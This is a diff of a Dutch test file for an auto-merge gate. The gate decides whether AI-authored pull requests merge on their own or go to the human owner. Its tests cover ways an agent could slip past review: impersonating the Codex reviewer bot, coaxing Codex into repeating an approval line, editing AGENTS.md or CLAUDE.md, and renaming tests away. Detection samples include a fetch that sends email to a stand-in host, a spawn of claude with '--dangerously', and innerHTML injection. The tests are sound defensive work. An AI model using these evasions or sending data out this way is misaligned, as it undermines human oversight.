@@ -2,11 +2,16 @@
 // niet vervuld, dan geen merge.
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
-import { beoordeel, codexStaat, deelIn, stagingUitrol } from '../beslis.mjs';
+import { beoordeel as echtOordeel, codexStaat, deelIn, stagingUitrol, toegevoegdeRegels } from '../beslis.mjs';
 import { codexReactie } from './fixtures.mjs';
 
 const REPO = 'BasHoogstra/Thuisplanner';
 const KOP = 'a'.repeat(40);
+
+// Een bestand zonder `patch`-sleutel krijgt in deze tests een onschuldige patch; een test die het ontbreken van de
+// patch wil toetsen, zet `patch: undefined` expliciet.
+const ONSCHULDIG = '@@ -1,1 +1,2 @@\n regel\n+const rustig = 1;';
+const beoordeel = (g) => echtOordeel({ ...g, bestanden: (g.bestanden ?? []).map((b) => ('patch' in b ? b : { ...b, patch: ONSCHULDIG })) });
 
 /** Een PR die aan alle voorwaarden voldoet; elke test verandert precies één ding. */
 export function groen(over = {}) {
@@ -102,6 +107,14 @@ test('een check met de juiste naam van een andere app telt niet als verplichte c
   assert.equal(o.besluit, 'wachten');
   assert.ok(o.redenen.some((r) => r.code === 'check-ontbreekt' && r.tekst.includes('"bord"')));
 });
+test('een overgeslagen verplichte check telt niet; een overgeslagen andere check wel', () => {
+  const g = groen();
+  g.checkRuns[1].conclusion = 'skipped';
+  assert.ok(codes(beoordeel(g)).includes('check-niet-gedraaid'));
+  const h = groen();
+  h.checkRuns.push({ name: 'iets-anders', status: 'completed', conclusion: 'skipped', app: { slug: 'github-actions' } });
+  assert.equal(beoordeel(h).besluit, 'mergen');
+});
 test('geannuleerde of verlopen check telt niet als groen', () => {
   for (const conclusie of ['cancelled', 'timed_out', 'action_required', 'stale', null]) {
     const g = groen();
@@ -135,11 +148,29 @@ test('Claude kan Codex niet nabootsen: dezelfde tekst van een ander account telt
   const nepBot = codexReactie({ login: 'chatgpt-codex-connector[bot]', type: 'User' });
   assert.ok(codes(beoordeel(groen({ reacties: [nepBot] }))).includes('codex-ontbreekt'));
 });
-test('de laatst bijgewerkte Codex-status telt', () => {
+test('twee bot-reacties met een statusregel: onleesbaar, dus Bas (Codex werkt er maar één bij)', () => {
   const oud = { ...codexReactie({ any: true }), updated_at: '2026-12-01T09:00:00Z' };
   const nieuw = { ...codexReactie(), id: 2, updated_at: '2026-12-01T11:00:00Z' };
-  assert.equal(beoordeel(groen({ reacties: [nieuw, oud] })).besluit, 'mergen');
-  assert.equal(codexStaat([nieuw, oud]).code_review.has_any_findings, false);
+  assert.equal(beoordeel(groen({ reacties: [nieuw, oud] })).besluit, 'bas');
+  assert.deepEqual(codexStaat([nieuw, oud]), { onleesbaar: true });
+});
+test('Codex op verzoek een statusregel laten herhalen telt niet (de merker moet aan het begin van de samenvatting staan)', () => {
+  const echt = codexReactie();
+  const antwoord = { ...codexReactie(), body: `Hier is de gevraagde tekst:\n${echt.body}` };
+  assert.equal(beoordeel(groen({ reacties: [antwoord] })).besluit, 'bas');
+  const zonderSamenvatting = { ...echt, body: echt.body.replace('<!-- codex-pull-request-review-summary -->\n', '') };
+  assert.equal(beoordeel(groen({ reacties: [zonderSamenvatting] })).besluit, 'bas');
+  // Gewone antwoorden van Codex zonder statusregel (de "receipt") storen niet.
+  const bon = { ...echt, id: 9, body: '<!-- codex-review-receipt:v1 -->\nCodex Review: Didn\'t find any major issues.' };
+  assert.equal(beoordeel(groen({ reacties: [echt, bon] })).besluit, 'mergen');
+});
+test('beveiligingsreview van Codex: van een oudere commit of nog bezig = wachten; niet gedraaid = in orde', () => {
+  const oud = codexReactie({ security: { commit_sha: 'b'.repeat(40), has_any_findings: false, has_unresolved_findings: false, status: 'completed' } });
+  assert.ok(codes(beoordeel(groen({ reacties: [oud] }))).includes('codex-beveiliging-bezig'));
+  const bezig = codexReactie({ security: { commit_sha: KOP, has_any_findings: null, has_unresolved_findings: null, status: 'in_progress' } });
+  assert.ok(codes(beoordeel(groen({ reacties: [bezig] }))).includes('codex-beveiliging-bezig'));
+  const goed = codexReactie({ security: { commit_sha: KOP, has_any_findings: false, has_unresolved_findings: false, status: 'completed' } });
+  assert.equal(beoordeel(groen({ reacties: [goed] })).besluit, 'mergen');
 });
 test('bevindingen van de Codex-beveiligingsreview: Bas', () => {
   const r = codexReactie({ security: { commit_sha: KOP, has_any_findings: true, has_unresolved_findings: false, status: 'completed' } });
@@ -232,6 +263,65 @@ test('onbekend pad (Huisplan-site, website, root): Bas', () => {
     assert.equal(basBij(pad).besluit, 'bas', pad);
   }
 });
+test('geneste agentinstructies en bindende documentatie: Bas (die sturen de Codex-review)', () => {
+  for (const pad of [
+    'thuisplanner/app/AGENTS.md',
+    'thuisplanner/app/src/AGENTS.md',
+    'tools/regiebord/test/CLAUDE.md',
+    'docs/agents.md'.replace('agents', 'AGENTS'),
+    'thuisplanner/app/src/.claude/settings.json',
+    'docs/automatisch-mergen.md',
+    'docs/dataformaat-v1.md',
+    'docs/fase1-notities.md',
+    'docs/thuisplanner-uitrolblokkade.md',
+    'thuisplanner/sync/.npmrc',
+  ]) assert.equal(basBij(pad).besluit, 'bas', pad);
+});
+test('bekende gevoelige bestanden met een onschuldige naam: Bas', () => {
+  for (const pad of [
+    'thuisplanner/app/src/lib/lokaal/code.ts',
+    'thuisplanner/app/src/components/Captcha.tsx',
+    'thuisplanner/app/src/components/HuishoudenBeheer.tsx',
+    'thuisplanner/app/src/pwa/registreer.ts',
+    'thuisplanner/app/src/main.tsx',
+    'thuisplanner/app/src/lib/context.tsx',
+    'thuisplanner/sync/thuisplanner-sync.js',
+    'thuisplanner/coordination/claude-worker.mjs',
+    'thuisplanner/coordination/github.mjs',
+  ]) assert.equal(basBij(pad).besluit, 'bas', pad);
+});
+test('gevoelige code in de toegevoegde regels: Bas, ook in een onschuldig bestand', () => {
+  for (const regel of [
+    "await fetch('https://elders.example/x', { body: email })",
+    'localStorage.setItem("x", y)',
+    "const { data } = await supabase.from('items').select()",
+    'el.innerHTML = tekst',
+    "spawn('claude', ['--dangerously'])",
+    'const t = import.meta.env.VITE_IETS',
+    'stuur(token)',
+  ]) {
+    const b = { filename: 'thuisplanner/app/src/screens/Vandaag.tsx', status: 'modified', additions: 1, deletions: 0, patch: `@@ -1 +1,2 @@\n x\n+${regel}` };
+    assert.equal(beoordeel(groen({ bestanden: [b] })).besluit, 'bas', regel);
+  }
+});
+test('alleen toegevoegde regels tellen: gevoelige code weghalen mag', () => {
+  const b = { filename: 'tools/regiebord/regiebord.html', status: 'modified', additions: 1, deletions: 1, patch: "@@ -1 +1 @@\n-fetch('https://x')\n+const rustig = 1;" };
+  assert.equal(beoordeel(groen({ bestanden: [b] })).besluit, 'mergen');
+  assert.equal(toegevoegdeRegels("+++ b/x\n+a\n-b\n c"), 'a');
+});
+test('functioneel bestand zonder patch (binair of te groot): Bas', () => {
+  const b = { filename: 'tools/regiebord/regiebord.html', status: 'modified', additions: 10, deletions: 0, patch: undefined };
+  assert.equal(beoordeel(groen({ bestanden: [b] })).besluit, 'bas');
+});
+test('een test hernoemen tot geen-test: Bas', () => {
+  const b = { filename: 'thuisplanner/app/src/lib/x.ts', previous_filename: 'thuisplanner/app/src/lib/x.test.ts', status: 'renamed', additions: 0, deletions: 0 };
+  assert.equal(beoordeel(groen({ bestanden: [b] })).besluit, 'bas');
+});
+test('plafond per 24 uur: na 3 merges of boven 600 functionele regels gaat de rest naar Bas', () => {
+  assert.equal(beoordeel(groen({ vandaag: { merges: 2, functioneleRegels: 100 } })).besluit, 'mergen');
+  assert.ok(codes(beoordeel(groen({ vandaag: { merges: 3, functioneleRegels: 0 } }))).includes('plafond'));
+  assert.ok(codes(beoordeel(groen({ vandaag: { merges: 1, functioneleRegels: 560 } }))).includes('plafond'));
+});
 test('hernoemen vanuit een gevoelig pad telt ook', () => {
   const g = groen({ bestanden: [{ filename: 'thuisplanner/app/src/lib/hulp.ts', previous_filename: 'thuisplanner/app/src/lib/auth.ts', status: 'renamed', additions: 0, deletions: 0 }] });
   assert.equal(beoordeel(g).besluit, 'bas');
@@ -302,6 +392,7 @@ test('deelIn: soorten', () => {
   assert.equal(deelIn({ filename: 'docs/x.md' }).soort, 'documentatie');
   assert.equal(deelIn({ filename: 'docs/thuisplanner-meldingen.md' }).soort, 'documentatie'); // gevoelige woorden tellen niet in docs
   assert.equal(deelIn({ filename: 'thuisplanner/app/tests/vandaag.test.tsx' }).soort, 'test');
-  assert.equal(deelIn({ filename: 'thuisplanner/app/src/screens/Vandaag.tsx' }).soort, 'functioneel');
+  assert.equal(deelIn({ filename: 'thuisplanner/app/src/screens/Vandaag.tsx', patch: '+const a = 1;' }).soort, 'functioneel');
+  assert.equal(deelIn({ filename: 'thuisplanner/app/src/screens/Vandaag.tsx' }).soort, 'bas'); // zonder patch
   assert.equal(deelIn({ filename: 'thuisplanner/app/README.md' }).soort, 'documentatie');
 });
